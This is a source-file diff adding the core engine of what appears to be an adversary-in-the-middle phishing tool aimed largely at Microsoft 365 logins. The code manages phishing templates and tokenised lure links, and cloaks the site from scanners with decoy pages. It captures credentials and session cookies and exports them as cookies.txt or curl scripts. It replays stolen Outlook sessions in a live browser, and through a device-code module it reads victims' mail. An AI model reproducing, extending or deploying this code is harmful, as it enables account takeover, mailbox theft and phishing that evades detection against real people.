@@ -1,0 +1,775 @@
+'use strict';
+
+// Engine: the object the Electron main process owns. It holds the DB, the
+// phishlet loader, the proxy and the export helpers, so IPC handlers are thin
+// and the same object can be driven headlessly by the smoke scripts.
+
+const fs = require('fs');
+const path = require('path');
+const tls = require('tls');
+const crypto = require('crypto');
+const { EventEmitter } = require('events');
+// `require('electron')` under plain node returns the binary path *string*, not
+// the API. Guard it so the engine also runs headless (scripts/serve.cjs) with
+// no Electron at all.
+let shell = null;
+try { const el = require('electron'); shell = (el && el.shell) || null; } catch (e) { shell = null; }
+
+const { openDb } = require('./db');
+const { PhishletLoader, loadFile } = require('./phishlets/loader');
+const { ProxyServer, compilePhishlet } = require('./proxy/server');
+const { mapHost } = require('./proxy/rewrite');
+const { Cloak, LureStore } = require('./proxy/cloak');
+const { BotGuard } = require('./proxy/botguard');
+const { AadInstanceDiscovery } = require('./proxy/aad');
+const { sessionWarnings, indicatorsFor } = require('./session-indicators');
+const { DeviceCodeManager } = require('./devicecode');
+const { setCa } = require('./devicecode/http');
+const { CookieJar, JarStore } = require('./proxy/cookies');
+const { AcmeManager, STAGING, PRODUCTION } = require('./certs/acme');
+const { CloudflareDnsHook } = require('./certs/cloudflare');
+const { Setup, validateDomain, validatePorts, checkDns } = require('./setup');
+const {
+  buildJsonExport, buildCookiesTxt, buildCurl, LiveSessionStore
+} = require('./export');
+
+class Engine extends EventEmitter {
+  constructor(options = {}) {
+    super();
+    this.root = options.root || path.resolve(__dirname, '..', '..');
+    this.dataDir = options.dataDir || path.join(this.root, 'data');
+    this.certDir = options.certDir || path.join(this.root, 'certs');
+    this.phishletDir = options.phishletDir || path.join(this.root, 'phishlets');
+    // Saved first-run settings win over the caller's defaults, so a packaged
+    // install keeps its chosen domain/ports across restarts.
+    this.setup = new Setup({ file: path.join(this.dataDir, 'setup.json') });
+    const saved = this.setup.get();
+    this.baseDomain = options.baseDomain || saved.baseDomain || 'aitm.test';
+    this.httpsPort = options.httpsPort || saved.httpsPort || 8443;
+    this.httpPort = options.httpPort || saved.httpPort || 8080;
+    // The live-session injector port. An out-of-band onboard run against an
+    // already-running server must pass 0 (ephemeral) to avoid clashing.
+    this.livePort = options.livePort != null ? options.livePort : (Number(saved.livePort) || 0);
+    // Bind address for the listeners that must be reachable by the *browser*
+    // (the proxy already binds 0.0.0.0): the live-cookie injector and the AAD
+    // discovery listener. 0.0.0.0 so a public deployment works out of the box;
+    // a lab with hosts entries still reaches it via 127.0.0.1.
+    this.bindAddress = options.bind || '0.0.0.0';
+    this.db = null;
+    this.loader = null;
+    this.proxy = null;
+    this.live = null;
+    this.aadDiscovery = null;
+    this.cloak = null;
+    this.lures = null;
+    this.started = false;
+    this.requests = [];
+    this.maxRequests = options.maxRequests || 500;
+    this.openExternal = options.openExternal || ((url) => (shell ? shell.openExternal(url) : console.log('[open]', url)));
+    this.lureDir = options.lureDir || path.join(this.root, 'lures');
+    // Injected from Electron's safeStorage; absent under a plain-node smoke run.
+    this.safeStorage = options.safeStorage || null;
+    this.clock = options.clock || (() => Date.now());
+  }
+
+  // ------------------------------------------------------------------ boot
+
+  async start() {
+    if (this.started) return this.status();
+    fs.mkdirSync(this.dataDir, { recursive: true });
+    fs.mkdirSync(this.certDir, { recursive: true });
+
+    this.db = openDb(path.join(this.dataDir, 'aitm.sqlite'));
+    // Schema first, before anything else may start. A pre-phase-10 database is
+    // migrated here; an already-migrated one is a no-op. If the assertion
+    // fails, boot fails loudly rather than half-working.
+    this.db.migrate();
+    this.db.assertSchema();
+    this.db.setMeta('startedAt', Date.now());
+
+    // Persist the cloak/lure signing secret and the lure list. Without this a
+    // restart invalidated every issued token and challenge cookie, so a browser
+    // that had already been challenged fell over with a blank page and the
+    // operator's lure silently stopped working.
+    const secret = this.db.getMeta('cloakSecret') || crypto.randomBytes(32).toString('hex');
+    this.db.setMeta('cloakSecret', secret);
+    const setupCfg = this.setup.get() || {};
+
+    this.lures = new LureStore({ secret });
+    this.lures.load(this.db.getMeta('lures', []));
+    this.cloak = new Cloak({
+      secret,
+      lures: this.lures,
+      baseDomain: this.baseDomain,
+      cover: setupCfg.cover || undefined,
+      turnstile: setupCfg.turnstile || undefined,
+      log: (type, detail) => this.emit('log', { type, ...detail })
+    });    this.botguard = new BotGuard({
+      log: (type, detail) => this.emit('log', { type, ...detail })
+    });
+
+    this.loader = new PhishletLoader({
+      dir: this.phishletDir,
+      baseDomain: this.baseDomain,
+      // The wizard's domain and port are authoritative: this closure re-reads
+      // both on every (re)load, so a change in completeSetup renames hosts and
+      // re-ports rewritten URLs without touching YAML.
+      compile: (doc) => compilePhishlet(doc, { baseDomain: this.baseDomain, httpsPort: this.httpsPort }),
+      onChange: (change) => this.onPhishletChange(change),
+      onError: (err) => this.emit('log', { type: 'phishlet-error', ...err })
+    });
+    this.loader.loadAll();
+    this.loader.watch();
+
+    const loaded = this.loader.report().loaded;
+    if (loaded.length === 0) {
+      this.emit('log', { type: 'warn', message: 'no phishlets loaded from ' + this.phishletDir });
+    }
+
+    this.proxy = new ProxyServer({
+      httpsPort: this.httpsPort,
+      httpPort: this.httpPort,
+      certDir: this.certDir,
+      db: this.db,
+      cloak: this.cloak,
+      botguard: this.botguard,
+      phishlets: loaded,
+      log: (type, detail) => this.emit('log', { type, ...detail }),
+      onCapture: (capture) => this.onCapture(capture),
+      onResponse: (record) => this.onRequest(record)
+    });
+    this.proxy.addPhishlet = this.proxy.addPhishlet.bind(this.proxy);
+
+    // The devicecode module talks to login.microsoftonline.com, which lab-setup
+    // now maps to our :443 listener (app-CA cert), so hand it the CA to trust.
+    setCa(this.proxy.ca ? this.proxy.ca.caPem() : null);
+
+    this.live = new LiveSessionStore({
+      // A fixed port (setup.json `livePort`, e.g. 8443) so a public deployment
+      // can firewall it; 0 = ephemeral for local/lab runs.
+      port: this.livePort,
+      bind: this.bindAddress,
+      // Serve the injector from the base domain over TLS so the planted cookies
+      // land on a host that actually owns them (see LiveSessionStore).
+      host: this.baseDomain,
+      tls: this.proxy.ca ? (() => {
+        const leaf = this.proxy.ca.leafFor(this.baseDomain);
+        return leaf ? { key: leaf.keyPem, cert: leaf.certPem } : null;
+      })() : null
+    });
+    await this.live.start();
+
+    // MSAL (the modern Outlook/office web apps) does instance discovery against
+    // the hardcoded real AAD host. Serve it so MSAL trusts our rewritten
+    // authority (see proxy/aad.js). When the proxy itself is on 443 it already
+    // receives login.microsoftonline.com and answers it, so no extra listener.
+    this.aadDiscovery = null;
+    if (this.httpsPort !== 443) {
+      this.aadDiscovery = new AadInstanceDiscovery({
+        ca: this.proxy.ca,
+        tls,
+        bind: this.bindAddress,
+        port: 443,
+        log: (type, detail) => this.emit('log', { type, ...detail })
+      });
+      await this.aadDiscovery.start();
+    }
+
+    // ACME. A Cloudflare API token in setup.json turns on DNS-01 (wildcard).
+    const cfCfg = this.setup.get() || {};
+    const dnsHook = cfCfg.cfToken
+      ? new CloudflareDnsHook({ token: cfCfg.cfToken, zone: cfCfg.cfZone || this.baseDomain, log: (type, detail) => this.emit('log', { type, ...detail }) })
+      : null;
+    this.acme = new AcmeManager({
+      dir: this.certDir,
+      dnsHook,
+      log: (type, detail) => this.emit('log', { type, ...detail })
+    });
+
+    // Phase 10. Constructed only after the schema assertion above has passed.
+    // It shares the DB file and the session schema and nothing else: it does
+    // not import the proxy and owns no HTTPS listener.
+    this.devicecode = new DeviceCodeManager({
+      db: this.db,
+      dataDir: this.dataDir,
+      lureDir: this.lureDir,
+      safeStorage: this.safeStorage,
+      openExternal: (url) => this.openExternal(url),
+      clock: this.clock,
+      log: (type, detail) => this.emit('log', { type, ...detail })
+    });
+    this.devicecode.onUpdate = (update) => this.emit('devicecode', update);
+    await this.devicecode.start();
+
+    await this.proxy.start();
+    this.started = true;
+    this.emit('started', this.status());
+    return this.status();
+  }
+
+  async stop() {
+    const wasStarted = this.started;
+    this.started = false;
+    // Tear down whatever exists, even after a PARTIAL start(): a failed
+    // proxy.start() (port already in use) still leaves the db, loader, live
+    // injector and AAD listener up, and an early return would leak them and hang
+    // the process.
+    try { if (this.loader) this.loader.unwatch(); } catch (err) { /* best effort */ }
+    try { if (this.proxy) await this.proxy.stop(); } catch (err) { /* best effort */ }
+    try { if (this.devicecode) await this.devicecode.stop(); } catch (err) { /* best effort */ }
+    try { if (this.live) await this.live.stop(); } catch (err) { /* best effort */ }
+    try { if (this.aadDiscovery) await this.aadDiscovery.stop(); } catch (err) { /* best effort */ }
+    try {
+      if (this.db) this.db.close();
+    } finally {
+      // Null it so a request that arrives during the stop/start gap sees "no
+      // db" (handled) rather than a closed handle ("database connection is not
+      // open").
+      this.db = null;
+    }
+    if (wasStarted) this.emit('stopped');
+  }
+
+  status() {
+    return {
+      started: this.started,
+      httpsPort: this.httpsPort,
+      httpPort: this.httpPort,
+      livePort: this.live ? this.live.port : null,
+      aadDiscoveryPort: this.aadDiscovery && this.aadDiscovery.active ? this.aadDiscovery.port : null,
+      baseDomain: this.baseDomain,
+      dbKind: this.db ? this.db.kind : 'none',
+      storeFallback: this.db && this.db.fallbackReason ? this.db.fallbackReason : null,
+      phishlets: this.loader ? this.loader.names() : [],
+      sessions: this.db ? this.db.count() : 0,
+      certs: this.proxy ? this.proxy.ca.list() : [],
+      caFingerprint: this.proxy ? this.proxy.ca.fingerprint() : null,
+      certReport: this.started ? this.certReport() : [],
+      devicecode: this.devicecode ? this.devicecode.describe() : null,
+      schemaVersion: this.db ? this.db.schemaVersion() : null
+    };
+  }
+
+  // -------------------------------------------------------------- phishlets
+
+  onPhishletChange(change) {
+    this.emit('log', { type: 'phishlets-changed', ...change });
+    const before = new Set((this.proxy.phishlets || []).map((p) => p.name));
+    for (const p of change.removed) this.proxy.removePhishlet(p);
+    for (const p of this.loader.report().loaded) this.proxy.addPhishlet(p);
+    this.emit('phishlets', this.loader.report());
+  }
+
+  listPhishlets() {
+    const report = this.loader.report();
+    return {
+      loaded: report.loaded.map((p) => ({
+        name: p.name,
+        baseDomain: p.baseDomain,
+        hosts: p.hosts.map((h) => ({
+          orig: h.orig_sub ? `${h.orig_sub}.${h.domain}` : h.domain,
+          phish: h.phish_sub ? `${h.phish_sub}.${p.baseDomain}` : p.baseDomain,
+          landing: h.landing
+        })),
+        captureCount: p.capture.length,
+        authUrls: p.authUrls,
+        cloak: p.cloak
+      })),
+      errors: report.errors,
+      files: report.files
+    };
+  }
+
+  readPhishlet(name) {
+    const entry = this.loader.report().files.find((f) => f.name === name);
+    if (!entry) throw new Error(`unknown phishlet: ${name}`);
+    return { name, file: entry.file, text: fs.readFileSync(entry.file, 'utf8') };
+  }
+
+  // Writes through a temp file + rename so the watcher never reads a partial
+  // document. Validation runs first so an invalid edit can be refused.
+  savePhishlet(name, text) {
+    const entry = this.loader.report().files.find((f) => f.name === name);
+    if (!entry) throw new Error(`unknown phishlet: ${name}`);
+    const tmp = `${entry.file}.tmp`;
+    fs.writeFileSync(tmp, text, 'utf8');
+    try {
+      loadFile(tmp, { baseDomain: this.baseDomain });
+    } catch (err) {
+      fs.unlinkSync(tmp);
+      return { ok: false, error: err.message, pathName: err.pathName || '', detail: err.detail || err.message };
+    }
+    fs.renameSync(tmp, entry.file);
+    this.loader.loadAll();
+    this.onPhishletChange({ changed: path.basename(entry.file), added: [], removed: [] });
+    return { ok: true, phishlets: this.listPhishlets() };
+  }
+
+  createPhishlet(text) {
+    const doc = loadFileFromText(text, this.baseDomain);
+    const file = path.join(this.phishletDir, `${doc.name}.yaml`);
+    if (fs.existsSync(file)) return { ok: false, error: `${doc.name}.yaml already exists` };
+    fs.writeFileSync(file, text, 'utf8');
+    this.loader.loadAll();
+    this.onPhishletChange({ changed: path.basename(file), added: [doc.name], removed: [] });
+    return { ok: true, phishlets: this.listPhishlets() };
+  }
+
+  // ------------------------------------------------------------------ lures
+
+  createLure({ phishlet, path: lurePath = '/', label = '', maxUses = 0, ttlMs = 0 } = {}) {
+    if (!this.loader.get(phishlet)) throw new Error(`unknown phishlet: ${phishlet}`);
+    const token = this.lures.create({ label, target: lurePath, maxUses, ttlMs, phishlet });
+    const phishHost = this.primaryHost(phishlet);
+    // Carries the real port so the URL is openable as-copied. On 443 it is
+    // implicit and stays clean.
+    const base = `https://${phishHost}${this.httpsPort === 443 ? '' : `:${this.httpsPort}`}`;
+    const pathAndToken = `${lurePath}${lurePath.includes('?') ? '&' : '?'}l=${token}`;
+    this.persistLures();
+    return {
+      token,
+      label,
+      phishlet,
+      path: lurePath,
+      url: `${base}${pathAndToken}`,
+      maxUses,
+      ttlMs,
+      createdAt: Date.now()
+    };
+  }
+
+  listLures() {
+    // Includes the ready-to-open URL (host + real port + token) so the UI never
+    // reconstructs it — manual reconstruction is how a truncated token ended up
+    // in a copied lure.
+    const first = this.loader.names()[0];
+    return this.lures.list().map((l) => {
+      const phishlet = l.phishlet || first;
+      let url = '';
+      if (phishlet) {
+        const phishHost = this.primaryHost(phishlet);
+        const port = this.httpsPort === 443 ? '' : `:${this.httpsPort}`;
+        const path = l.target || '/';
+        url = `https://${phishHost}${port}${path}${path.includes('?') ? '&' : '?'}l=${l.token}`;
+      }
+      return { ...l, phishlet, url };
+    });
+  }
+
+  revokeLure(token) {
+    const removed = this.lures.revoke(token);
+    this.persistLures();
+    return removed;
+  }
+
+  persistLures() {
+    try {
+      this.db.setMeta('lures', this.lures.toJSON());
+    } catch (err) {
+      this.emit('log', { type: 'warn', message: `could not persist lures: ${err.message}` });
+    }
+  }
+
+  primaryHost(name) {
+    const p = this.loader.get(name);
+    if (!p) return this.baseDomain;
+    const first = p.hosts[0];
+    return first.phish_sub ? `${first.phish_sub}.${p.baseDomain}` : p.baseDomain;
+  }
+
+  // --------------------------------------------------------------- sessions
+
+  listSessions(limit = 200, offset = 0) {
+    if (!this.db) return [];
+    return this.db.listSessions({ limit, offset }).map((s) => ({
+      ...s,
+      phishlet: s.phishlet,
+      hasCreds: s.creds_count > 0
+    }));
+  }
+
+  sessionDetail(id) {
+    if (!this.db) return null;
+    const session = this.db.getSession(id);
+    if (!session) return null;
+    const latest = this.db.latestCookies(id);
+    const phishlet = this.loader.get(session.phishlet);
+    const creds = {};
+    for (const c of session.captures) {
+      if (c.kind === 'credential' && !(c.name in creds)) creds[c.name] = c.value;
+    }
+    const sessions = session.captures.filter((c) => c.kind === 'session');
+    const cookies = latest ? latest.cookies : [];
+    return {
+      ...session,
+      credentials: creds,
+      sessionArtefacts: sessions,
+      // Warnings the operator needs to see before trusting the session.
+      warnings: sessionWarnings(session, cookies),
+      indicators: indicatorsFor(session.phishlet),
+      latestCookies: latest,
+      phishletInfo: phishlet ? {
+        name: phishlet.name,
+        baseDomain: phishlet.baseDomain,
+        hosts: phishlet.hosts.map((h) => ({
+          orig: h.orig_sub ? `${h.orig_sub}.${h.domain}` : h.domain,
+          phish: h.phish_sub ? `${h.phish_sub}.${phishlet.baseDomain}` : phishlet.baseDomain
+        }))
+      } : null
+    };
+  }
+
+  exportSession(id, format) {
+    const session = this.db.getSession(id);
+    if (!session) throw new Error(`unknown session: ${id}`);
+    const latest = this.db.latestCookies(id);
+    const cookies = latest ? latest.cookies : [];
+    const phishletDoc = this.loader.get(session.phishlet);
+    const phishletYaml = phishletDoc ? {
+      name: phishletDoc.name,
+      targetDomain: phishletDoc.baseDomain
+    } : null;
+
+    const primary = this.primaryHost(session.phishlet);
+    const targetUrl = `https://${primary}${this.httpsPort === 443 ? '' : `:${this.httpsPort}`}/`;
+
+    if (format === 'cookies.txt') {
+      return { format, filename: `session-${id.slice(0, 8)}-cookies.txt`, content: buildCookiesTxt(cookies, id) };
+    }
+    if (format === 'curl') {
+      return {
+        format,
+        filename: `session-${id.slice(0, 8)}.sh`,
+        content: buildCurl(cookies, { url: targetUrl, method: 'GET' })
+      };
+    }
+    if (format === 'json') {
+      const payload = buildJsonExport({
+        session,
+        phishlet: phishletYaml,
+        snapshot: latest,
+        cookies,
+        request: null
+      });
+      return { format, filename: `session-${id.slice(0, 8)}.json`, content: JSON.stringify(payload, null, 2) };
+    }
+    throw new Error(`unknown export format: ${format}`);
+  }
+
+  async openLiveSession(id) {
+    const session = this.db.getSession(id);
+    if (!session) throw new Error(`unknown session: ${id}`);
+    const latest = this.db.latestCookies(id);
+    if (!latest) throw new Error('session has no cookie snapshot yet');
+    // Re-scope the captured jar to the CURRENT apex. A session captured under an
+    // earlier base domain (the operator changed it) still carries that domain on
+    // every cookie, and planting `Domain=<old>` onto `<new>` hosts means the
+    // browser drops them and the live browser lands logged out. `__Host-` must
+    // stay host-only (no Domain).
+    const cookies = (latest.cookies || []).map((c) => ({
+      ...c,
+      domain: /^__Host-/.test(c.name) ? '' : (this.baseDomain || c.domain)
+    }));
+    // A capture taken through the Copilot/Outlook-home-page (OHP) flow carries
+    // `Cascade.*`, `Ohp*`, `ASLBSA*`, `CAS_PROGRAM`, `SSRUserType`, `OH.RNG`,
+    // `CS` and per-request `.AspNetCore.*` nonce/correlation cookies. Those steer
+    // OWA into the cascade `/cascadeauth/...silentauth?auth=MsaOnly` path, which
+    // fails against the captured ESTSAUTH and lands on the marketing page. Drop
+    // them for a replay; OWA regenerates what it needs.
+    if (session.phishlet === 'microsoft') {
+      const cascade = /^(Cascade\.|Ohp|ASLBSA|CAS_PROGRAM|SSRUserType|OH\.RNG|CS$)|\.AspNetCore\./;
+      for (let i = cookies.length - 1; i >= 0; i--) if (cascade.test(cookies[i].name)) cookies.splice(i, 1);
+    }
+    // The modern OWA app picks its auth path from the presence of two cookies:
+    // with `OIDC`/`OWAAppIdType` it runs the OIDC/common silent flow (which works
+    // off the captured ESTSAUTH); without them it falls into the cascade
+    // (`/cascadeauth/...silentauth?auth=MsaOnly`) path, which fails and lands on
+    // the marketing page. A capture taken on a non-OWA page (e.g. the account
+    // picker) lacks them, so plant the two constants for a microsoft replay.
+    if (session.phishlet === 'microsoft') {
+      const have = new Set(cookies.map((c) => c.name));
+      for (const [name, value] of [['OIDC', '1'], ['OWAAppIdType', 'Exchange']]) {
+        if (have.has(name)) continue;
+        cookies.push({
+          name, value, domain: this.baseDomain || '', path: '/', secure: true,
+          httpOnly: false, sameSite: 'None', expires: null, maxAge: null,
+          origHost: 'outlook.cloud.microsoft', phishHost: session.host || ''
+        });
+      }
+    }
+    const primary = this.primaryHost(session.phishlet);
+    // A lure token is what makes the cloak's referrer gate pass on the first
+    // hit; without it the live browser gets the 404 decoy. One stable lure per
+    // phishlet, reused.
+    const lure = this.liveLure(session.phishlet);
+    const port = this.httpsPort === 443 ? '' : `:${this.httpsPort}`;
+    // Prefer the phishlet's `live_target` (an app URL): the login-host root
+    // drags the whole M365 portal -> m365 -> Copilot chain, whose client MSAL
+    // bootstrap re-auths in a loop, while an app happy with the SSO cookie
+    // settles at once.
+    const target = this.liveTarget(session.phishlet) || { host: primary, path: '/' };
+    const targetUrl = `https://${target.host}${port}${target.path}${target.path.includes('?') ? '&' : '?'}l=${lure}`;
+    const token = this.live.register({ cookies, targetUrl, phishHost: target.host });
+    const url = this.live.url(token);
+    this.emit('log', { type: 'open-live', sessionId: id, url, target: targetUrl });
+    await this.openExternal(url);
+    return { url, target: targetUrl, cookieCount: latest.cookies.length, expiresInMs: this.live.ttlMs };
+  }
+
+  // Resolve a phishlet's `live_target` (an ORIGIN url like
+  // `outlook.office.com/mail/`) to our phish host + path.
+  liveTarget(phishletName) {
+    const compiled = (this.proxy && this.proxy.phishlets || []).find((p) => p.name === phishletName);
+    if (!compiled || !compiled.liveTarget) return null;
+    const slash = compiled.liveTarget.indexOf('/');
+    const origHost = slash === -1 ? compiled.liveTarget : compiled.liveTarget.slice(0, slash);
+    const targetPath = slash === -1 ? '/' : compiled.liveTarget.slice(slash);
+    const host = mapHost(origHost, compiled.hostMap);
+    if (!host) return null;
+    return { host, path: targetPath };
+  }
+
+  // A reusable lure for live-session targets. `label: 'live'` keeps it out of the
+  // way of campaign lures and lets us find it again on the next open.
+  liveLure(phishletName) {
+    const existing = this.lures.list().find((l) => l.phishlet === phishletName && l.label === 'live');
+    if (existing) return existing.token;
+    if (!this.loader.get(phishletName)) return '';
+    return this.createLure({ phishlet: phishletName, path: '/', label: 'live' }).token;
+  }
+
+  requestLog(limit = 200) {
+    return this.db.requestLog(limit);
+  }
+
+  // ------------------------------------------------------------------- ACME
+
+  // Issue (or renew) a certificate for a phishlet's base domain. HTTP-01 uses
+  // the proxy's own plain-HTTP listener, so nothing else has to be running.
+  async issueCert({ domain, challenge = 'http-01', staging = false, email = '', altNames = null } = {}) {
+    const target = domain || this.baseDomain;
+    if (!target) throw new Error('issueCert: domain required');
+    if (!this.acme) throw new Error('engine not started');
+
+    this.acme.directoryUrl = staging ? STAGING : PRODUCTION;
+    // DNS-01 is how you get the wildcard the phish subdomains need. `*.apex`
+    // covers one label only, and LE rejects `*.*.apex` — so also request the
+    // ACTUAL deep hosts the phishlets serve (`copilot.cloud.<apex>`,
+    // `aadcdn.msauth.<apex>`, …) as explicit SANs.
+    let names = altNames;
+    if (!names) {
+      // Enumerate the EXACT phish hosts every phishlet can hand the browser:
+      // run each declared origin host through the same `mapHost` the page
+      // rewriter uses. `*.<apex>` covers one label; anything deeper (e.g.
+      // `copilot.cloud.<apex>`) becomes an explicit SAN. LE rejects `*.*.<apex>`.
+      const deep = new Set();
+      try {
+        for (const p of (this.proxy && this.proxy.phishlets) || []) {
+          for (const h of (p.hosts || [])) {
+            const orig = h.orig_sub ? `${h.orig_sub}.${h.domain}` : h.domain;
+            const phish = mapHost(orig, p.hostMap);
+            if (phish && phish.endsWith(`.${p.baseDomain}`) &&
+                phish.split('.').length > p.baseDomain.split('.').length + 1) {
+              deep.add(phish);
+            }
+          }
+        }
+      } catch (err) { /* fall back to apex + wildcard only */ }
+      names = [target, `*.${target}`, ...[...deep].sort()].slice(0, 95);
+    }
+    const cert = await this.acme.issueAndInstall({
+      ca: this.proxy.ca,
+      domain: target,
+      altNames: names,
+      challenge,
+      tokens: this.proxy.acmeTokens,
+      email: email || `admin@${target}`
+    });
+    this.emit('cert', cert);
+    return { ...cert, certs: this.certReport() };
+  }
+
+  certReport() {
+    if (!this.acme) return [];
+    return this.acme.inspect(this.proxy.ca);
+  }
+
+  caPem() {
+    return this.proxy ? this.proxy.ca.caPem() : null;
+  }
+
+  // -------------------------------------------------------------- devicecode
+  // Thin delegates. The module owns its own state; the engine just exposes it
+  // over IPC and projects its results into the shared DB.
+
+  dcDescribe() {
+    if (!this.devicecode) return null;
+    return { ...this.devicecode.describe(), sessions: this.devicecode.listSessions() };
+  }
+
+  dcBegin(provider, options) {
+    const started = this.devicecode.begin(provider, options || {});
+    return { ...started, sessions: this.devicecode.listSessions() };
+  }
+
+  dcCancel(sessionId) {
+    this.devicecode.cancel(sessionId);
+    return this.devicecode.listSessions();
+  }
+
+  dcDetail(sessionId) {
+    return this.devicecode.sessionDetail(sessionId);
+  }
+
+  dcWriteLure(sessionId, options) {
+    const result = this.devicecode.writeLure(sessionId, options || {});
+    return { ...result, filename: result.path ? path.basename(result.path) : null };
+  }
+
+  dcSaveConfig(patch) {
+    const config = this.devicecode.saveConfig(patch || {});
+    return { config, providers: this.devicecode.providerInfo() };
+  }
+
+  dcExport(sessionId, format) {
+    if (format === 'json') {
+      const content = JSON.stringify(this.devicecode.exportJson(sessionId), null, 2);
+      return { format, filename: `devicecode-${sessionId}.json`, content };
+    }
+    if (format === 'curl') {
+      return { format, filename: `devicecode-${sessionId}.sh`, content: this.devicecode.exportCurl(sessionId) };
+    }
+    if (format === 'mailconfig') {
+      const content = JSON.stringify(this.devicecode.buildMailConfig(sessionId), null, 2);
+      return { format, filename: `mailconfig-${sessionId}.json`, content };
+    }
+    throw new Error(`unknown device-code export: ${format}`);
+  }
+
+  dcIdentity(identityId) {
+    return this.devicecode.identityDetail(identityId);
+  }
+
+  dcIdentities() {
+    return this.devicecode.identities();
+  }
+
+  dcListMail(sessionId, limit) {
+    return this.devicecode.listMail(sessionId, limit);
+  }
+
+  dcReadMail(sessionId, id) {
+    return this.devicecode.readMail(sessionId, id);
+  }
+
+  dcOpenWebmail(sessionId) {
+    return this.devicecode.openWebmail(sessionId);
+  }
+
+  // ------------------------------------------------------------------ setup
+
+  async setupStatus() {
+    return this.setup.status();
+  }
+
+  saveSetup(patch = {}) {
+    const next = { ...this.setup.get(), ...patch };
+    const domain = validateDomain(next.baseDomain);
+    if (!domain.ok) return { ok: false, field: 'baseDomain', error: domain.reason };
+    const ports = validatePorts(next.httpPort, next.httpsPort);
+    if (!ports.ok) return { ok: false, field: 'ports', error: ports.reason };
+
+    this.setup.save(patch);
+    return {
+      ok: true,
+      warning: [domain.warning, ports.warning].filter(Boolean).join('; ') || null,
+      setup: this.setup.get()
+    };
+  }
+
+  async setupDnsCheck(domain) {
+    const target = domain || this.baseDomain;
+    const check = validateDomain(target);
+    if (!check.ok) return { ok: false, reason: check.reason, results: [] };
+    return checkDns(target.toLowerCase());
+  }
+
+  // Finish the wizard: persist, then restart the listeners on the new ports so
+  // the change takes effect without a relaunch.
+  async completeSetup(patch = {}) {
+    const saved = this.saveSetup(patch);
+    if (!saved.ok) return saved;
+
+    const next = this.setup.get();
+    this.setup.complete(patch);
+
+    const domainChanged = next.baseDomain !== this.baseDomain;
+    const portsChanged = next.httpPort !== this.httpPort || next.httpsPort !== this.httpsPort;
+
+    if (domainChanged) {
+      this.baseDomain = next.baseDomain;
+      this.loader.baseDomain = next.baseDomain;
+      this.loader.loadAll();
+    }
+
+    if (portsChanged || domainChanged) {
+      this.httpsPort = next.httpsPort;
+      this.httpPort = next.httpPort;
+      await this.proxy.stop();
+      this.proxy.httpsPort = this.httpsPort;
+      this.proxy.httpPort = this.httpPort;
+      this.proxy.phishlets.forEach((p) => this.proxy.ca.leafFor(p.baseDomain));
+      await this.proxy.start();
+      // Rewritten URLs embed the port via the host map, so recompile now that
+      // this.httpsPort has changed.
+      this.loader.loadAll();
+    }
+
+    return { ok: true, status: this.status(), setup: this.setup.get() };
+  }
+
+  recentRequests() {
+    return this.requests.slice(-100).reverse();
+  }
+
+  onRequest(record) {
+    this.requests.push({
+      at: record.at,
+      method: record.method,
+      host: record.host,
+      url: record.url,
+      status: record.status,
+      phishlet: record.phishlet,
+      sessionId: record.sessionId,
+      bytes: record.bytes,
+      ms: record.ms,
+      cloak: record.cloak || null
+    });
+    if (this.requests.length > this.maxRequests) this.requests.splice(0, this.requests.length - this.maxRequests);
+    this.emit('request', this.requests[this.requests.length - 1]);
+  }
+
+  onCapture(capture) {
+    this.emit('capture', capture);
+    this.emit('sessions', this.listSessions(50));
+  }
+}
+
+// Text -> validated document, reusing the loader's validator so the editor and
+// the filesystem take identical paths.
+function loadFileFromText(text, baseDomain) {
+  const yaml = require('js-yaml');
+  const { validateDocument } = require('./phishlets/loader');
+  let doc;
+  try {
+    doc = yaml.load(text, { schema: yaml.JSON_SCHEMA });
+  } catch (err) {
+    throw new Error(`yaml: ${err.message.split('\n')[0]}`);
+  }
+  if (!doc) throw new Error('document is empty');
+  if (baseDomain && doc.base_domain === undefined) doc.base_domain = baseDomain;
+  validateDocument(doc, '(editor)');
+  return doc;
+}
+
+module.exports = { Engine, loadFileFromText };
